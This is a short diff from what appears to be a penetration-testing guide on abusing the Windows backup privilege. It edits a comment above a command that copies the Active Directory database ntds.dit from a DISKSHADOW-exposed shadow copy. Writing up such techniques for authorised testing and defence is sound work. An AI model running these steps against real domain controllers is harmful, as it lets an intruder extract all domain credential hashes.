@@ -109,7 +109,7 @@ DISKSHADOW> expose %cdrive% E:
 DISKSHADOW> end backup
 DISKSHADOW> exit
 
-# Copy NTDS.dit from shadow copy
+# Copy NTDS.dit from shadow copy use robocopy builtin util
 Copy-FileSeBackupPrivilege E:\Windows\NTDS\ntds.dit C:\Tools\ntds.dit
 ```
 
